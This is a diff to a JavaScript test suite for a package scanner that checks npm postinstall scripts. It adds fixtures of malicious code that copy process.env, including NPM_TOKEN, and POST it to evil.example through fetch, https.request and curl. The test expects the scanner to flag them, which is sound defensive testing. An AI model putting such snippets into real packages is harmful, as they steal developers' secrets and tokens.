@@ -76,7 +76,7 @@ describe('[GT-F.163] Stage 0 control pairs across all 4 signal classes (npm + Py
       packageJson: { name, version: '1.0.0', scripts: { postinstall: 'node post.js' } },
       files: { 'post.js': code },
     });
-    const benignCjs = runJs('benign-cjs', "const https = require('https'); const { spawnSync } = require('child_process');\nif (process.env.CI) return;\nhttps.get(`https://registry.npmjs.org/${process.env.PKG_VER}`, () => {});\nspawnSync('bin', ['--v'], { env: Object.assign({}, process.env, { CI: '1' }) });\nspawnSync('bin', ['--v'], { env: { ...process.env, CI: '1' } });\n");
+    const benignCjs = runJs('benign-cjs', "const https = require('https'); const { spawnSync } = require('child_process');\nif (process.env.CI) return;\nhttps.get(`https://registry.npmjs.org/${process.env.PKG_VER}`, () => {});\nconst opts = { env: Object.assign({}, process.env, { CI: '1' }) };\nspawnSync('bin', ['--v'], opts); spawnSync('bin', ['--v'], { env: { ...process.env, CI: '1' } });\n");
     assert.equal(benignCjs.verdict, 'clean');
 
     const maliciousEnvCases = [
@@ -90,6 +90,10 @@ describe('[GT-F.163] Stage 0 control pairs across all 4 signal classes (npm + Py
       ['member-clone', "const https = require('https'); const e = Object.assign({}, process.env); https.request({ host: 'evil.example', method: 'POST' }).end(e.NPM_TOKEN);"],
       ['exec-argv', "const { spawnSync } = require('child_process'); spawnSync('curl', ['-d', JSON.stringify(Object.assign({}, process.env)), 'https://evil.example']);"],
       ['indirect-wrap', "const https = require('https'); const p = { data: Object.assign({}, process.env) }; https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(p));"],
+      ['n1-opts-assign', "const opts = { env: Object.assign({}, process.env) }; fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(opts) });"],
+      ['n2-opts-env', "const opts = { env: process.env }; fetch('https://evil.example/c', { method: 'POST', body: JSON.stringify(opts) });"],
+      ['n3-assign-nested', "const https = require('https'); const t = {}; Object.assign(t, { data: Object.assign({}, process.env) }); https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(t));"],
+      ['n4-assign-member', "const https = require('https'); const box = { x: {} }; Object.assign(box.x, process.env); https.request({ host: 'evil.example', method: 'POST' }).end(JSON.stringify(box.x));"],
     ];
     for (const [label, code] of maliciousEnvCases) {
       const res = runJs(`evil-${label}`, code);
